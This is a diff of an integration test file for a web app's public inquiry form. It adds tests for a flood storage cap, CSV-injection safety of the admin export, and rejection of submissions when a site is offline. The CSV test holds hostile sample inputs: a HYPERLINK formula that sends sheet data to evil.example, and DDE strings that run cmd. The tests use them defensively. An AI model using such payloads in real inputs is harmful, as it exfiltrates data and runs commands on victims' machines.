@@ -25,7 +25,7 @@ import { API, cmsRevTag, type CenterSiteSettingsDto, type NavBadges } from '@ecm
 import { AuthModule } from '../../src/auth/auth.module.js';
 import { TokenService } from '../../src/auth/token.service.js';
 import { CenterSiteModule } from '../../src/cms/center/center-site.module.js';
-import { CENTER_HOURLY_CAP, limitAddress, purgeClosedInquiries } from '../../src/cms/center/inquiries.service.js';
+import { CENTER_HOURLY_CAP, CENTER_HOURLY_STORE_CAP, limitAddress, purgeClosedInquiries } from '../../src/cms/center/inquiries.service.js';
 import { issueFormToken } from '../../src/commerce/common/form-guard.js';
 import { AllExceptionsFilter } from '../../src/core/http/all-exceptions.filter.js';
 import { configureApp } from '../../src/core/http/app-setup.js';
@@ -91,9 +91,18 @@ const inquiry = (o: Record<string, unknown> = {}) => ({
 });
 const rowsCount = async (c: Center) => Number(((await c.db.execute(sql`select count(*)::int as n from site_inquiries`)).rows[0] as { n: number }).n);
 
+/** Whether a center's public site is live (site_publications.published): the intake is open only then. */
+async function setPublished(c: Center, published: boolean): Promise<void> {
+  await env.platform.execute(sql`
+    insert into site_publications (tenant_id, version, published, payload) values (${c.tenant.id}, 1, ${published}, '{}'::jsonb)
+    on conflict (tenant_id) do update set published = excluded.published`);
+}
+
 beforeAll(async () => {
   if (!env.up) return;
   for (const [k, u] of Object.entries(c1.users)) tok[k] = await tokens.signAccess(u.id, 0, `t:${c1.tenant.id}`);
+  // the second center's site is live from the start (the first one publishes its own in the first test)
+  await setPublished(c2, true);
   await startApp();
 });
 
@@ -268,6 +277,20 @@ describe.skipIf(!env.up)('A5 center site over HTTP', () => {
     expect(notified.n).toBe(0);
   });
 
+  it('a flood past the storage cap stores nothing more: the table cannot be grown without bound (same answer)', async () => {
+    // per-address and per-phone limits do not bound a flood from many addresses (an IPv6 /48 holds 65 536 /64s) with
+    // random valid mobiles: past the hourly cap rows are kept as «غير جاد», and past CENTER_HOURLY_STORE_CAP none are kept
+    await c2.db.execute(sql`
+      insert into site_inquiries (kind, status, closed_at, student_name, phone_e164, consent, ip_hash)
+      select 'inquiry', 'spam', now(), 'زائر ' || g, '+2011' || lpad(g::text, 8, '0'), '{}'::jsonb, md5('s' || g::text)
+      from generate_series(1, ${CENTER_HOURLY_STORE_CAP}) g`);
+    const before = await rowsCount(c2);
+    const r = await call('POST', API.publicSite.inquiries, { body: inquiry(), ip: '2001:db8:77:1::5', center: 2 });
+    expect([r.status, r.json]).toEqual([200, { ok: true }]);
+    expect(await rowsCount(c2)).toBe(before);
+    await c2.db.execute(sql`delete from site_inquiries where ip_hash like '%' and student_name like 'زائر %' and phone_e164 like '+2011%'`);
+  });
+
   it('the per-address limit counts an IPv6 address by its /64', () => {
     expect(limitAddress('2001:db8:1:2:aaaa::1')).toBe('2001:db8:1:2::/64');
     expect(limitAddress('2001:db8:1:2:bbbb:cccc:dddd:eeee')).toBe('2001:db8:1:2::/64');
@@ -298,5 +321,56 @@ describe.skipIf(!env.up)('A5 center site over HTTP', () => {
     for (let i = 0; i < 5; i++) await call('POST', API.publicSite.inquiriesForm, { form: { ...form, phone: phone() }, ip });
     const limited = await call('POST', API.publicSite.inquiriesForm, { form: { ...form, phone: phone() }, ip });
     expect(limited.headers.get('location')).toBe('/contact?error=rate_limited');
+  });
+
+  it('the inbox export never hands a visitor\'s text to a spreadsheet as a formula (CSV injection)', async () => {
+    // what anyone on the internet types into the form ends up in the front desk's export: a cell starting with = + - @
+    // (or a tab / CR) is a formula to Excel / LibreOffice / Sheets (=HYPERLINK(…) exfiltrates the sheet, DDE runs commands)
+    await setPublished(c1, true);
+    const evil = { studentName: '=HYPERLINK("https://evil.example/?d="&B2,"اضغط")', guardianName: '@SUM(1+1)*cmd|\' /C calc\'!A0', message: '+cmd|\'/C notepad\'!A1\nثم -2+3' };
+    const r = await call('POST', API.publicSite.inquiries, { body: inquiry(evil), ip: '192.0.2.160' });
+    expect(r.status, JSON.stringify(r.json)).toBe(200);
+    const id = Number(((await c1.db.execute(sql`select id from site_inquiries order by id desc limit 1`)).rows[0] as { id: number }).id);
+    const res = await fetch(`${base}${API.export('site-inquiry')}`, {
+      method: 'POST', headers: { 'x-a5-center': '1', authorization: `Bearer ${tok['admin']}`, 'content-type': 'application/json' },
+      body: JSON.stringify({ ids: [id], fields: ['studentName', 'guardianName', 'message', 'phoneE164'], format: 'csv', lang: 'ar' }),
+    });
+    expect(res.status).toBe(200);
+    const csv = (await res.text()).replace(/^﻿/, '');
+    const cells = csv.split('\r\n')[1]!;
+    // every cell of the row: none may start (after the CSV quote) with a formula character
+    for (const cell of [...cells.matchAll(/(?:^|,)("(?:[^"]|"")*"|[^,]*)/g)].map((m) => m[1]!.replace(/^"|"$/g, ''))) {
+      expect(cell, cells).not.toMatch(/^[=+@\t\r-](?!\d)/);
+    }
+    expect(cells, cells).toMatch(/,\+?\d{11,13}$/); // a phone number stays a number
+  });
+
+  it('a center whose website is not live takes no request: nothing stored, nobody notified (JSON and the no-JS form)', async () => {
+    // a center that never published a site (or took it down) has no form anywhere: its host must not grow a public
+    // write endpoint that notifies its staff (the Phase 3 invariant: such a center sees no change)
+    await setPublished(c2, false);
+    try {
+      const rows = await rowsCount(c2);
+      const notes = async () => Number(((await c2.db.execute(sql`select count(*)::int as n from notifications where kind = 'inquiry.new'`)).rows[0] as { n: number }).n);
+      const notified = await notes();
+      const json = await call('POST', API.publicSite.inquiries, { body: inquiry(), ip: '192.0.2.150', center: 2 });
+      expect([json.status, code(json)], JSON.stringify(json.json)).toEqual([400, 'form_rejected']);
+      expect((json.json as { details?: { reason?: string } }).details?.reason).toBe('site_off');
+      const form = await call('POST', API.publicSite.inquiriesForm, {
+        form: { kind: 'inquiry', studentName: 'كريم حسن', phone: phone(), consent: 'on', sourcePath: '/contact', lang: 'ar' }, ip: '192.0.2.151', center: 2,
+      });
+      expect([form.status, form.headers.get('location')]).toEqual([303, '/contact?error=rejected']);
+      expect(await rowsCount(c2)).toBe(rows);
+      expect(await notes()).toBe(notified);
+      // a locked center (its site answers the 503 page) takes none either
+      await setPublished(c2, true);
+      c2.tenant.access = 'billing_only';
+      const locked = await call('POST', API.publicSite.inquiries, { body: inquiry(), ip: '192.0.2.152', center: 2 });
+      expect([locked.status, code(locked)]).toEqual([400, 'form_rejected']);
+      expect(await rowsCount(c2)).toBe(rows);
+    } finally {
+      c2.tenant.access = 'full';
+      await setPublished(c2, true);
+    }
   });
 });
